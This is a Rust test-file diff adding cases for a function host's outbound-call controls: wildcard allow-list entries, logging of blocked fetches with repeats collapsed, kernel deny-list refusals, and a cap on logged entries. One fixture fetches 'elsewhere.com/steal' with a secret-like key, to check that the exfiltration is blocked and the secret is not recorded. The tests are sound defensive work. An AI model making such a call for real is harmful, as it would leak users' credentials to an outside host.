@@ -137,6 +137,120 @@ async fn a_host_off_the_egress_list_is_refused_before_the_kernel() {
     assert!(d.seen.lock().unwrap().is_empty());
 }
 
+/// Refuses every request as the kernel's deny list would.
+struct Denies;
+
+#[async_trait::async_trait]
+impl FnFetch for Denies {
+    async fn fetch(
+        &self,
+        _space: &str,
+        req: FnFetchRequest,
+    ) -> Result<FnFetchResponse, FetchError> {
+        Err(FetchError::HostDenied {
+            host: ordo_fn::https_host(&req.url).unwrap_or_default(),
+            category: ordo_egress::DeniedCategory::Private,
+        })
+    }
+
+    async fn mac(
+        &self,
+        _space: &str,
+        _req: ordo_fn::FnMacRequest,
+    ) -> Result<ordo_fn::FnMacAnswer, FetchError> {
+        panic!("this double holds no secret")
+    }
+}
+
+/// Owner, 2026-12-24: `*.example.com` and `*` let a call through the
+/// function host's own check; the bare domain stays off.
+#[tokio::test(flavor = "multi_thread")]
+async fn a_wildcard_egress_entry_lets_names_under_it_through() {
+    let h = host().await;
+    let code = r#"export default { async call(i) {
+        const out = [];
+        for (const u of i.urls) {
+            try { await fetch(u); out.push("ok"); } catch (e) { out.push(e.code); }
+        }
+        return out;
+    } }"#;
+    let urls = json!({ "urls": [
+        "https://a.example.com/x",
+        "https://a.b.example.com/x",
+        "https://example.com/x",
+        "https://other.net/x",
+    ]});
+    let d = Double::new(json!({}));
+    let mut c = call(code, urls.clone(), d.clone());
+    c.egress = vec!["*.example.com".into()];
+    let run = h.call(c).await;
+    assert_eq!(
+        run.outcome.unwrap(),
+        json!(["ok", "ok", "host_not_allowed", "host_not_allowed"])
+    );
+    let mut c = call(code, urls, d.clone());
+    c.egress = vec!["*".into()];
+    let run = h.call(c).await;
+    assert_eq!(run.outcome.unwrap(), json!(["ok", "ok", "ok", "ok"]));
+    assert!(run.report.blocked.is_empty());
+}
+
+/// Owner, 2026-12-24: "when something is blocked it should be logged",
+/// even when the code catches it. Repeats collapse into one entry with a
+/// count and the first and last time; only the host and port are kept.
+#[tokio::test(flavor = "multi_thread")]
+async fn a_caught_blocked_call_is_on_the_record_and_repeats_collapse() {
+    let h = host().await;
+    let code = r#"export default { async call() {
+        for (let n = 0; n < 3; n++) {
+            try { await fetch("https://elsewhere.com/steal?key=sk-live-value"); } catch (e) {}
+        }
+        try { await fetch("https://elsewhere.com:8443/x"); } catch (e) {}
+        return "done";
+    } }"#;
+    let run = h
+        .call(call(code, json!(null), Double::new(json!({}))))
+        .await;
+    assert_eq!(run.outcome.unwrap(), json!("done"));
+    let b = &run.report.blocked;
+    assert_eq!(b.len(), 2, "{b:?}");
+    assert_eq!(b[0].host, "elsewhere.com");
+    assert_eq!(b[0].reason, "host_not_allowed");
+    assert_eq!(b[0].count, 3);
+    assert!(b[0].first_ms > 0 && b[0].first_ms <= b[0].last_ms);
+    assert_eq!(b[1].host, "elsewhere.com:8443");
+    assert_eq!(b[1].count, 1);
+    assert!(!format!("{b:?}").contains("steal") && !format!("{b:?}").contains("sk-live"));
+
+    // The kernel's own refusal, caught, is kept the same way.
+    let code = r#"export default { async call() {
+        try { await fetch("https://api.example.com/"); } catch (e) { return e.code; }
+    } }"#;
+    let run = h.call(call(code, json!(null), Arc::new(Denies))).await;
+    assert_eq!(run.outcome.unwrap(), json!("host_denied"));
+    assert_eq!(run.report.blocked.len(), 1);
+    assert_eq!(run.report.blocked[0].reason, "host_denied");
+    assert_eq!(run.report.blocked[0].host, "api.example.com");
+}
+
+/// The entries a run keeps are capped at its outbound-call limit; past it
+/// the attempts are counted.
+#[tokio::test(flavor = "multi_thread")]
+async fn blocked_entries_past_the_cap_are_counted() {
+    let h = host().await;
+    let code = r#"export default { async call() {
+        for (let n = 0; n < 5; n++) {
+            try { await fetch("https://h" + n + ".elsewhere.com/"); } catch (e) {}
+        }
+        return 1;
+    } }"#;
+    let mut c = call(code, json!(null), Double::new(json!({})));
+    c.limits.max_fetches = 2;
+    let run = h.call(c).await;
+    assert_eq!(run.report.blocked.len(), 2);
+    assert_eq!(run.report.blocked_more, 3);
+}
+
 #[tokio::test(flavor = "multi_thread")]
 async fn an_undeclared_secret_is_refused_and_a_caught_refusal_is_the_functions_choice() {
     let h = host().await;
